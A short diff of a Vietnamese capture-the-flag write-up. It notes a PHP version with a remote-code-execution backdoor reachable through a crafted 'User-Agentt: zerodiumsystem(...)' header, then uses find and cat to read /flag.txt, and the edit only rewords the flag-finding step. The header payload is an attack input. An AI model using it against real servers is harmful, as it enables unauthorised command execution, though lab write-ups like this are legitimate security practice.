@@ -6,6 +6,5 @@ PORT   STATE SERVICE VERSION
 |_http-title:  Admin Dashboard
 Thử search thi thấy ở version này , php đang lỗi RCE bằng cách chèn thêm header 
 User-Agentt: zerodiumsystem('+cmd+')
-Dùng lệnh find / -name "*flag*" thì ra khá nhiều kết quả nhưng khi cat full đường dẫn 
-đó thì lại không ra flag . Nên đổi thành find / -name "*flag.txt" thì thấy chỉ cần
-cat /flag.txt là được
+Dùng lệnh find / -name "*flag*" thì ra khá nhiều kết quả và flag ở /flag.txt
+cat /flag.txt là được flag
